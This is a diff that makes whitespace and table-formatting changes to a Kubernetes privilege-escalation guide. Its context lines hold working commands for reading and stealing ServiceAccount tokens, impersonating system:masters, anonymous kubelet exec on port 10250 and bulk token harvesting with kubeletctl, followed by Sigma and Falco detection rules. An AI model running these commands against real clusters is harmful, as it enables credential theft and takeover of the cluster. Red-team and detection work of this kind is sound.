@@ -11,6 +11,7 @@ the fastest path to cluster-admin — frequently without any kernel/runtime esca
 ## 0. Establish identity & enumerate
 
 Every pod (unless opted out) mounts a ServiceAccount (SA) token:
+
 ```bash
 TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
 CA=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
@@ -25,7 +26,7 @@ k auth can-i --list                                       # what THIS SA can do
 ## 1. RBAC privilege-escalation primitives
 
 | Permission held | Escalation |
-| -----------------|-----------|
+| ----------------- | ----------- |
 | `create pods` (+ a privileged/SA you can target) | Schedule a pod with `hostPath:/`, `privileged`, or mounting a more-privileged SA → escape/impersonate. |
 | `pods/exec`, `pods/attach` | Exec into a pod running a more-privileged SA and steal *its* token. |
 | `get/list secrets` | Read SA tokens / TLS keys cluster-wide (incl. `bootstrap-token`, cloud creds). |
@@ -47,6 +48,7 @@ kubectl --as=system:masters get secrets -A
 ```
 
 ### Concrete: steal a stronger token via exec
+
 ```bash
 # find a pod whose SA has more rights, then read its mounted token:
 k exec -it <priv-pod> -- cat /var/run/secrets/kubernetes.io/serviceaccount/token
@@ -65,6 +67,7 @@ Critically, this path **bypasses the API-server audit log and admission control 
 GuardDuty/EKS, Azure Defender, and GCP native detection never see it — it is invisible to API-audit-based
 tooling. Long-term fix: KEP-2862 fine-grained kubelet authorization (GA in Kubernetes v1.33); AKS applies
 updated RBAC automatically on v1.33+.
+
 ```bash
 # Via the API server proxy (uses your nodes/proxy GET):
 k get --raw \
@@ -80,6 +83,7 @@ python3 scripts/kubelet_exec.py --apiserver "$APISERVER" --token "$TOKEN" \
 A misconfigured kubelet with `--anonymous-auth=true` (or `authorization-mode=AlwaysAllow`) exposes RCE
 on every pod on the node with **no credentials**. Even when authed, a stolen node/SA token often
 suffices.
+
 ```bash
 # enumerate pods, then exec — anonymous case:
 curl -sk https://NODE:10250/pods | jq -r '.items[]|.metadata.namespace+"/"+.metadata.name'
@@ -88,12 +92,14 @@ curl -sk -X POST "https://NODE:10250/run/<ns>/<pod>/<container>" -d "cmd=id"
 kubeletctl --server NODE exec "id" -p <pod> -c <container> -n <ns>
 kubeletctl --server NODE scan token        # harvest every pod's SA token on the node
 ```
+
 The :10250 read-only/exec endpoints are reachable from any pod unless a NetworkPolicy blocks it —
 restricting workload→:10250 is the key defense-in-depth control.
 
 ## Detection
 
 **API-server audit (Sigma-style) — RBAC escalation:**
+
 ```yaml
 title: Kubernetes RBAC Escalation (cluster-admin bind / escalate / impersonate)
 logsource: { product: kubernetes, service: audit }
@@ -106,7 +112,9 @@ detection:
   condition: bind or escalate
 level: high
 ```
+
 **Falco — SA token read / privileged exec:**
+
 ```yaml
 - rule: Read Kubernetes Service Account Token
   condition: open_read and container and fd.name endswith "secrets/kubernetes.io/serviceaccount/token"
@@ -114,6 +122,7 @@ level: high
   output: "SA token read (cmd=%proc.cmdline cid=%container.id)"
   priority: WARNING
 ```
+
 **For the nodes/proxy / kubelet path you cannot rely on API audit** — deploy runtime/L7 monitoring
 of WebSocket upgrades and exec streams to the kubelet, and monitor the **kubelet access log** for
 `/exec`,`/run`,`/attach` and direct :10250 hits from workload IPs. **IOCs:** `kubectl auth can-i`
